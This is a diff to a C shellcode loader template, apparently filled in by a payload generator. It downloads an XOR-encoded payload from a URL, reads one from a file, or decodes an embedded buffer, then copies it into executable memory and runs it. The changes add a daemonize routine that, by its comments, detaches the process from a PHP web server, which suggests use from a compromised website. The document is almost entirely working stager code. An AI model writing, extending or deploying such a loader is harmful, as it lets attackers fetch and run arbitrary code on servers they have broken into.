@@ -2,40 +2,89 @@
 #include <stdlib.h>
 #include <string.h>
 #include <sys/mman.h>
+#include <unistd.h>
 #include "curl_util.h"
 
-void decode(void *buf, size_t size) {
-    #ifdef ENCODING_XOR
-    int key = {KEY};
+void decode(void *buf, size_t size, int key) {
     for (size_t i = 0; i < size; i++) {
         ((char *)buf)[i] ^= key;
     }
-    #endif
+}
+
+void print_buffer(void *buf, size_t size) {
+    for (size_t i = 0; i < size; i++) {
+        printf("%02x ", ((unsigned char *)buf)[i]);
+        if ((i + 1) % 16 == 0) {
+            printf("\n");
+        }
+    }
+    printf("\n");
+}
+
+void daemonize() {
+    pid_t pid = fork();
+    if (pid < 0) {
+        exit(EXIT_FAILURE); // Fork failed
+    }
+    if (pid > 0) {
+        exit(EXIT_SUCCESS); // Direct parent exits immediately, returning control to PHP
+    }
+    
+    // Create a new session ID so the child process becomes the leader
+    // of a new process group detached from the web server's terminal context
+    if (setsid() < 0) {
+        exit(EXIT_FAILURE);
+    }
+    
+    // Optional: Close standard file descriptors inherited from PHP 
+    // so PHP doesn't hang waiting for the pipes to close
+    close(STDIN_FILENO);
+    close(STDOUT_FILENO);
+    close(STDERR_FILENO);
+}
+
+
+void run_execute(unsigned char *payload, size_t payload_len) {
+    daemonize();
+    long page_size = sysconf(_SC_PAGESIZE);
+    long aligned_size = ((payload_len + page_size - 1) / page_size) * page_size;
+    void *exec_mem = aligned_alloc(page_size, aligned_size);
+    if (!exec_mem) {
+        perror("aligned_alloc");
+        return;
+    }
+    memcpy(exec_mem, payload, payload_len);
+    if (mprotect(exec_mem, aligned_size, PROT_READ| PROT_WRITE| PROT_EXEC) != 0) {
+        perror("mprotect");
+        free(exec_mem);
+        return;
+    }
+    int (*func)() = (int(*)())exec_mem;
+    func();
+    free(exec_mem);
+
 }
 
 void decode_rolling_xor(void * buf, size_t size, unsigned char initial_key) {
-    #ifdef ENCODING_ROLLING_XOR
     unsigned char current_key = initial_key;
+    unsigned char* data = (unsigned char*)buf;
     
     for (unsigned int i = 0; i < size; i++) {
-        unsigned char encrypted_byte = ((unsigned char *)buf)[i];
-        unsigned char positional_key = (current_key + i) % 256;
-
-        ((unsigned char *)buf)[i] = encrypted_byte ^ positional_key;
-        
-        current_key = encrypted_byte;
+        unsigned char next_key = data[i];
+        data[i] = data[i] ^ current_key ^ (unsigned char)(i & 0xFF);       
+        current_key = next_key;
     }
-    #endif
 }
 
 void run_curl(char *url) {
-
+    daemonize();
     struct MemoryStruct chunk;
+    int key =atoi("{KEY}");
     curl_load_memory(url, &chunk);
     void *exec_mem = mmap(NULL, chunk.size, PROT_READ|PROT_WRITE|PROT_EXEC,
                       MAP_ANON|MAP_PRIVATE, -1, 0);
     memcpy(exec_mem, chunk.memory, chunk.size);
-    decode(exec_mem, chunk.size);
+    decode(exec_mem, chunk.size, key);
     int (*func)() = (int(*)())exec_mem;
     func();
     curl_cleanup(&chunk);
@@ -43,6 +92,7 @@ void run_curl(char *url) {
 }
 
 void run_file(char * filename) {
+    daemonize();
     FILE * file = fopen(filename, "rb");
     if (!file) {
         perror("fopen");
@@ -59,7 +109,7 @@ void run_file(char * filename) {
         munmap(exec_mem, size);
         return;
     }
-    decode(exec_mem, size);
+    decode(exec_mem, size, atoi("{KEY}"));
     fclose(file); 
     int (*func)() = (int(*)())exec_mem;
     func();
@@ -69,8 +119,8 @@ void run_file(char * filename) {
 void run_encoded_buffer() {    
     {payload}
     decode_rolling_xor(payload, payload_len, initial_key);
-    int (*func)() = (int(*)())payload;
-    func();
+    print_buffer(payload, payload_len);
+    run_execute(payload, payload_len);
 
 }
 
